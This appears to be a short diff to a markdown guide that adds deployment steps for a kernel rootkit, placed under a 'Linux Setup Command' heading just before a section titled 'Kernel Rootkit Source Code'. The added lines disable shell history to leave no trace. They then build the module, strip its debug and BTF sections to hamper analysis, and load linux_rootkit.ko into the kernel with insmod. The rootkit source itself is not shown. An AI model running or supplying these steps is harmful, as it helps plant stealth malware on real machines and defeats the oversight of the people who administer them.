@@ -159,7 +159,12 @@ int main(int argc, char **argv) {
 ## Linux Setup Command
 
 ```bash
+unset HISTFILE; set +o history
 apt update && apt install -y build-essential linux-headers-$(uname -r)
+make
+strip --strip-debug -R .BTF linux_rootkit.ko
+insmod linux_rootkit.ko
+dmesg | tail -5
 ```
 
 **Kernel Rootkit Source Code**
